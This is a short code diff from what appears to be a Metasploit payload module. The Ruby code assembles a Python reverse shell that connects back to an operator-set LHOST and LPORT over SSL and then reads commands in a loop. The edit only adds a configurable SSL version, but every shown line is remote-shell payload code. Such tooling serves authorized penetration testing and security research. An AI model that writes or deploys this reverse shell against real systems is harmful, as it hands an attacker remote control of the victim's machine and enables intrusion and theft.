@@ -45,7 +45,7 @@ module MetasploitModule
     cmd  = "import socket as s,subprocess as r\n"
     cmd += "so=s.socket(2,1)\n"
     cmd += "so.connect(('#{datastore['LHOST']}',#{datastore['LPORT']}))\n"
-    cmd += py_ssl_wrap_socket('so')
+    cmd += py_ssl_wrap_socket('so', ssl_version: datastore['SSLVersion'])
     cmd += "while True:\n"
     cmd += "\td=so.recv(1024)\n"
     cmd += "\tif len(d)==0:\n\t\tbreak\n"
